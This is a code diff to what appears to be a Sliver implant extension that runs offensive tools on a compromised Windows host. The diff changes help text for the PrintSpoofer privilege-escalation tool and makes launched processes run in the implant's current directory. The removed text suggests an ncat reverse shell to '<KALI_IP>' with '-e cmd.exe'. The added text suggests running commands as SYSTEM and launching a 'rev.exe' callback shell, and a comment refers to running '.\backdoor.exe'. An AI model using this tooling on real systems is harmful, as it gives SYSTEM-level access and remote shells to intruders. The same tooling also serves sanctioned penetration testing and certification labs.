@@ -307,16 +307,13 @@ static int run_tool(size_t index, char *args, uint32_t size, sliver_output cb) {
     if (has_interactive_console_flag(tools[index].name, input)) {
         return emit(cb,
             "ERROR: -i/--interactive needs a real console to attach to, but this "
-            "extension always runs tools headless (stdio redirected to a log file, "
-            "no window). The process would start and do nothing visible, and the "
-            "log would stay empty.\n"
-            "Use non-interactive mode instead and read the result with "
-            "oscp-tool-output, e.g.:\n"
-            "  oscp-printspoofer -- '-c \"whoami\"'\n"
-            "For a real interactive SYSTEM shell, have PrintSpoofer launch a "
-            "callback instead of relying on captured stdout, e.g. with the "
-            "bundled oscp-ncat as a listener on your Kali box:\n"
-            "  oscp-printspoofer -- '-c \"ncat.exe <KALI_IP> <PORT> -e cmd.exe\"'\n");
+            "extension runs tools headless, so interactive mode is unavailable.\n"
+            "Run the command as SYSTEM non-interactively instead. PrintSpoofer "
+            "does not echo the launched program's output, so either redirect it "
+            "to a file and read that back:\n"
+            "  oscp-printspoofer -- '-c \"cmd /c whoami > C:\\Windows\\Temp\\o.txt\"'   (then: cat C:\\Windows\\Temp\\o.txt)\n"
+            "or fire a callback shell to a listener on your Kali box:\n"
+            "  oscp-printspoofer -- '-c \".\\rev.exe\"'   (relative paths resolve in the session's current directory)\n");
     }
     wchar_t wide_args[4097] = {0};
     if (size && !MultiByteToWideChar(CP_UTF8, MB_ERR_INVALID_CHARS, input, -1, wide_args, 4097))
@@ -365,8 +362,13 @@ static int run_tool(size_t index, char *args, uint32_t size, sliver_output cb) {
     startup.hStdInput = null_input;
     startup.hStdOutput = log;
     startup.hStdError = log;
+    /* lpCurrentDirectory = NULL: run in the implant's current directory (what
+     * Sliver's `cd`/`pwd` show) rather than the staging folder, so relative
+     * paths like ".\backdoor.exe" resolve where the operator expects. The tool
+     * exe itself is launched by absolute path, and the bundled script wrappers
+     * locate their files via $PSScriptRoot, so neither needs the staging cwd. */
     BOOL ok = CreateProcessW(application, command, NULL, NULL, TRUE, CREATE_NO_WINDOW,
-                             NULL, dir, &startup, &process);
+                             NULL, NULL, &startup, &process);
     CloseHandle(null_input);
     CloseHandle(log);
     if (!ok) {
